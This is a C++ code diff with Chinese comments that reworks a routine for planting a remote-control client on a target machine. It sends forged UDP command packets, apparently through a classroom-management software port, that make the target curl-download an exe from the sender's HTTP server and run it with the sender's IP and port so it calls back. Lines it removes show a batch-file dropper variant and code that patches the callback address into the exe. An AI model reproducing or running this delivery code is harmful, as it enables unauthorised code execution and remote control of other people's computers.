@@ -45,8 +45,8 @@ static std::atomic<bool> g_deployBusy{false};
 //  - 只服务本次投递登记过的文件名 token（/c?n=c<8位hex>.exe），其余一律 404。
 // ---------------------------------------------------------------------------
 static std::mutex g_httpMu;
-static std::string g_httpFile;                 // 已写入回连配置的客户端 exe
-static std::mutex g_prepMu;                    // 串行化 PrepareDeployFile / ResetDeployFile
+static std::string g_clientImage;              // 内嵌客户端原始镜像（原样发送，不再改写配置）
+static std::mutex g_prepMu;                    // 串行化 PrepareDeployFile
 std::atomic<uint16_t> g_httpPort{0};
 std::atomic<bool> g_httpRunning{false};
 static std::atomic<bool> g_deployFileReady{false};
@@ -179,11 +179,7 @@ static void HandleHttpClient(SOCKET c, const std::string& peerIp) {
     std::string data;
     {
         std::lock_guard<std::mutex> lk(g_httpMu);
-        if (!g_httpFile.empty()) {
-            std::ifstream f(std::filesystem::u8path(g_httpFile), std::ios::binary);
-            if (f) data.assign(std::istreambuf_iterator<char>(f),
-                               std::istreambuf_iterator<char>());
-        }
+        data = g_clientImage;
     }
 
     if (data.empty()) {
@@ -305,40 +301,25 @@ static void EnsureHttpServer() {
         std::thread(HttpServerThread).detach();
 }
 
-// 释放内嵌客户端并写入本机回连配置（IP:监听端口）。
-// 写入与 HTTP 线程读文件都在 g_httpMu 下进行，切网卡重写时不会读到半截 exe。
-static bool ExtractResToFile(const wchar_t* name, const std::string& pathUtf8);
-static bool PatchClientConfig(const std::string& pathUtf8,
-                              const std::string& ip, int port);
+// 提取内嵌客户端到内存镜像（只做一次）。回连地址由运行命令参数传入
+// （`C:\Users\Public\cXXXXXXXX.exe /restart <服务端IP> <端口>`），
+// 不再向 exe 改写 RCDCFG 配置块，因此换网卡 / 多网卡无需重新准备文件。
 static bool PrepareDeployFileLocked() {
     if (g_deployFileReady.load()) return true;
-    std::string local = GetLocalIPv4();
-    if (local.empty()) return false;
-
-    wchar_t tmp[MAX_PATH] = {0};
-    GetTempPathW(MAX_PATH, tmp);
-    std::string tmpExe = WideToUtf8(std::wstring(tmp) + L"CIM2Client.exe");
-
+    HRSRC r = FindResourceW(nullptr, L"CIM2CLIENT", MAKEINTRESOURCEW(10));
+    if (!r) return false;
+    DWORD sz = SizeofResource(nullptr, r);
+    HGLOBAL g = LoadResource(nullptr, r);
+    void* p = g ? LockResource(g) : nullptr;
+    if (!p || !sz) return false;
     std::lock_guard<std::mutex> hlk(g_httpMu);
-    bool ok = ExtractResToFile(L"CIM2CLIENT", tmpExe) &&
-              PatchClientConfig(tmpExe, local, g_port);
-    if (!ok) {
-        DeleteFileW(std::filesystem::u8path(tmpExe).c_str());
-        return false;
-    }
-    g_httpFile = tmpExe;
+    g_clientImage.assign((const char*)p, sz);
     g_deployFileReady.store(true);
     return true;
 }
 bool PrepareDeployFile() {
     std::lock_guard<std::mutex> plk(g_prepMu);
     return PrepareDeployFileLocked();
-}
-// 设置里切换网卡后：按新 IP 重新写一份内嵌客户端的回连配置
-void ResetDeployFile() {
-    std::lock_guard<std::mutex> plk(g_prepMu);
-    g_deployFileReady.store(false);
-    PrepareDeployFileLocked();
 }
 
 static std::string FixedW(const std::string& utf8, size_t slot) {
@@ -426,63 +407,6 @@ static bool SendUdpRaw(const std::string& ip, int port, const std::string& data)
     return n == (int)data.size();
 }
 
-static bool ExtractResToFile(const wchar_t* name, const std::string& pathUtf8) {
-    HRSRC r = FindResourceW(nullptr, name, MAKEINTRESOURCEW(10));
-    if (!r) return false;
-    DWORD sz = SizeofResource(nullptr, r);
-    HGLOBAL g = LoadResource(nullptr, r);
-    if (!sz || !g) return false;
-    void* p = LockResource(g);
-    if (!p) return false;
-    std::wstring wp = Utf8ToWide(pathUtf8);
-    HANDLE f = CreateFileW(wp.c_str(), GENERIC_WRITE, 0, nullptr,
-                           CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, nullptr);
-    if (f == INVALID_HANDLE_VALUE) return false;
-    DWORD wrote = 0;
-    BOOL ok = WriteFile(f, p, sz, &wrote, nullptr);
-    CloseHandle(f);
-    return ok && wrote == sz;
-}
-
-static bool PatchClientConfig(const std::string& pathUtf8,
-                              const std::string& ip, int port) {
-    std::fstream f(std::filesystem::u8path(pathUtf8),
-                   std::ios::in | std::ios::out | std::ios::binary);
-    if (!f) return false;
-    std::string data((std::istreambuf_iterator<char>(f)),
-                     std::istreambuf_iterator<char>());
-    // "RCDCFG:" 在 exe 里可能出现多次：代码里的字符串字面量（紧邻字体名等
-    // 其它数据）在前，真正的 128 字节配置块 kConfigBlock 在后。必须定位到
-    // 内容符合 "RCDCFG:<ip>:<port>" 格式的那一处，否则会把配置写进代码段，
-    // 客户端仍读默认的 127.0.0.1:6600，导致投递"成功"却永远不上线。
-    size_t pos = std::string::npos;
-    for (size_t p = data.find("RCDCFG:"); p != std::string::npos;
-         p = data.find("RCDCFG:", p + 1)) {
-        // 取到该处结尾（配置块以 \0 填充），校验是否符合 RCDCFG:IP:PORT
-        size_t e = data.find('\0', p + 7);
-        if (e == std::string::npos || e - (p + 7) < 3) continue;
-        std::string cur = data.substr(p + 7, e - (p + 7));
-        size_t colon = cur.rfind(':');
-        if (colon == std::string::npos) continue;
-        std::string h = cur.substr(0, colon);
-        int pt = std::atoi(cur.c_str() + colon + 1);
-        if (h.empty() || pt <= 0 || pt > 65535) continue;
-        if (p + 128 > data.size()) continue;
-        pos = p;
-        break;
-    }
-    if (pos == std::string::npos) return false;
-    std::string cfg = "RCDCFG:" + ip + ":" + std::to_string(port);
-    if (cfg.size() >= 128) return false;
-    std::fill(data.begin() + pos, data.begin() + pos + 128, '\0');
-    std::memcpy(&data[pos], cfg.data(), cfg.size());
-    f.clear();
-    f.seekp(0);
-    f.write(data.data(), (std::streamsize)data.size());
-    f.flush();
-    return f.good();
-}
-
 // 生成本次投递唯一的远程文件名：c<8位十六进制>.exe（同时是 HTTP 下载 token）
 static std::string MakeClientName() {
     static std::atomic<unsigned> seq{0};
@@ -558,36 +482,15 @@ static void DeployThreadProc(int studentNo, int comdPort) {
 
     std::string url = "http://" + local + ":" + std::to_string(hp) + "/c?n=" + name;
     std::string remotePath = "C:\\Users\\Public\\" + name;
-    std::string batPath = "C:\\Users\\Public\\" + name.substr(0, name.size() - 4) + ".bat";
 
-    if (g_deployBat) {
-        // bat 分批：三条很短的 echo 写入 bat，再执行。
-        // 注意：.bat 不是可执行文件，极域的 CreateProcessW 无法直接运行，
-        //       必须交给 cmd.exe /c 执行（旧版直接把 .bat 当程序运行，是投递失败的根因之一）。
-        DeployStatus("HTTP " + std::to_string(hp) + " 已就绪，正在分批写入 bat：" + url);
-        SendUdpRaw(target, comdPort,
-                   BuildComdRun("cmd.exe", "/c echo @echo off>" + batPath));
-        Sleep(300);
-        SendUdpRaw(target, comdPort,
-                   BuildComdRun("cmd.exe",
-                                "/c echo curl -s -S -L -o " + remotePath + " " + url +
-                                ">>" + batPath));
-        Sleep(300);
-        SendUdpRaw(target, comdPort,
-                   BuildComdRun("cmd.exe",
-                                "/c echo start \"\" " + remotePath + " /restart>>" + batPath));
-        Sleep(300);
-        SendUdpRaw(target, comdPort, BuildComdRun("cmd.exe", "/c \"" + batPath + "\""));
-    } else {
-        // 直连：单条 curl 下载（默认方式，与实测可用的初代一致）。
-        // 只发一次：UDP 命令要么到达执行、要么没通，不做重复连发。
-        // --retry 2 由 curl 自己应对瞬时网络波动。
-        DeployStatus("HTTP " + std::to_string(hp) + " 已就绪，正在下发下载指令：" + url);
-        std::string args = "-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
-                           remotePath + "\" \"" + url + "\"";
-        std::string dlPkt = BuildComdRun("curl.exe", args);
-        SendUdpRaw(target, comdPort, dlPkt);
-    }
+    // 直接下发一条 curl 下载命令（只发一次；瞬时波动由 curl --retry 自己处理）。
+    // 运行命令不再跟在命令行里，而是等服务端确认下载完整（token 对应的 HTTP 请求
+    // 收完并关闭连接）后再单发。
+    DeployStatus("HTTP " + std::to_string(hp) + " 已就绪，正在下发下载指令：" + url);
+    std::string args = "-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
+                       remotePath + "\" \"" + url + "\"";
+    std::string dlPkt = BuildComdRun("curl.exe", args);
+    SendUdpRaw(target, comdPort, dlPkt);
 
     // 只等本次 token 的完成事件（HTTP 响应全部发出且对端 curl 收完关闭连接），最多 30 秒。
     bool got = WaitDownloadDone(name, 30000);
@@ -600,11 +503,11 @@ static void DeployThreadProc(int studentNo, int comdPort) {
         return;
     }
     DeployStatus("客户端文件已完整送达（目标 " + target + "），正在启动客户端...");
-    if (!g_deployBat) {
-        // 运行命令只发一次；统一带 /restart：旧实例会被优雅关闭后由新实例接管。
-        std::string runPkt = BuildComdRun(remotePath, "/restart");
-        SendUdpRaw(target, comdPort, runPkt);
-    }
+    // 运行命令只发一次，带 `IP 端口` 参数让客户端直接回连（不依赖改写 exe 配置块）；
+    // /restart：已运行的旧实例会被优雅关闭后由新实例接管。
+    std::string runPkt = BuildComdRun(remotePath, "/restart " + local + " " +
+                                                   std::to_string(g_port));
+    SendUdpRaw(target, comdPort, runPkt);
     DeployStatus("完成。客户端启动后会自动连回 " + local + ":" + std::to_string(g_port));
     g_deployBusy.store(false);
 }
